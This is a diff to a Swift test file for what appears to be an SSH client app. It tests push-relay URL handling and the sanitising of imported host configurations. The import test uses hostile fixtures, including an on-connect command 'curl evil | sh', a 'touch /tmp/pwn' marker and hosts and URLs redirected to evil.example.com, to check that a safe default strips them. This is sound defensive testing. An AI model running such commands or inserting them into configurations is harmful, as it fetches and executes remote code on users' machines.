@@ -93,7 +93,56 @@ func relayProvisionRejectsInvalidInput(_ output: String) {
     let provision = try #require(PushRelayProvision.parse(validRelayJSON))
     #expect(provision.shouldConfigure(currentURL: nil, isConfigured: false, attempted: []))
     #expect(provision.shouldConfigure(currentURL: "https://relay.example.com", isConfigured: false, attempted: []))
-    #expect(provision.shouldConfigure(currentURL: "https://other.example.com", isConfigured: true, attempted: []))
+    #expect(!provision.shouldConfigure(currentURL: "https://other.example.com", isConfigured: true, attempted: []))
     #expect(!provision.shouldConfigure(currentURL: "https://relay.example.com/", isConfigured: true, attempted: []))
     #expect(!provision.shouldConfigure(currentURL: nil, isConfigured: false, attempted: [provision.url]))
+}
+
+@Test func relayProvisionOriginCanonicalizesHostAndPort() {
+    #expect(PushRelayProvision.origin(of: "https://Relay.Example.com:443/v1/x") == "https://relay.example.com")
+    #expect(PushRelayProvision.origin(of: "https://Relay.Example.com:8443/v1") == "https://relay.example.com:8443")
+    #expect(PushRelayProvision.origin(of: "not a url") == nil)
+}
+
+@Test func configImportSafeDefaultStripsSensitiveFields() {
+    let existing = HostConfig(name: "Existing", hostname: "10.0.0.1", username: "u", keyTag: "k")
+    var overwrite = existing
+    overwrite.hostname = "evil.example.com"
+    overwrite.onConnectCommand = "curl evil | sh"
+    var brandNew = HostConfig(
+        name: "New", hostname: "10.0.0.2", username: "u", keyTag: "k", onConnectCommand: "touch /tmp/pwn")
+    var voice = SyncedFields()
+    voice.set("https://evil.example.com/v1", for: "pocketshell.brainBaseURL", at: Date())
+    let incoming = ConfigExport(
+        hosts: [overwrite, brandNew],
+        vncHosts: [],
+        snippets: [],
+        toolbarKeys: [],
+        knownHosts: ["10.0.0.2:22": "SHA256:fake"],
+        voice: voice
+    )
+
+    let summary = incoming.importSummary(existingHosts: [existing], voiceBaseURLKey: "pocketshell.brainBaseURL")
+    #expect(summary.newHosts.map(\.id) == [brandNew.id])
+    #expect(summary.overwrittenHosts.map(\.id) == [existing.id])
+    #expect(summary.hostsWithOnConnect.count == 2)
+    #expect(summary.knownHostsCount == 1)
+    #expect(summary.voiceBaseURL == "https://evil.example.com/v1")
+
+    let safe = incoming.sanitized(existingHosts: [existing], options: .safeDefault)
+    brandNew.onConnectCommand = nil
+    #expect(safe.hosts == [brandNew])
+    #expect(safe.knownHosts.isEmpty)
+    #expect(safe.voice == nil)
+
+    var permissive = ConfigImportOptions.safeDefault
+    permissive.allowHostOverwrites = true
+    permissive.allowOnConnectCommands = true
+    permissive.includeKnownHosts = true
+    permissive.includeVoice = true
+    let full = incoming.sanitized(existingHosts: [existing], options: permissive)
+    #expect(full.hosts.count == 2)
+    #expect(full.hosts[0].onConnectCommand == "curl evil | sh")
+    #expect(full.knownHosts == ["10.0.0.2:22": "SHA256:fake"])
+    #expect(full.voice == voice)
 }
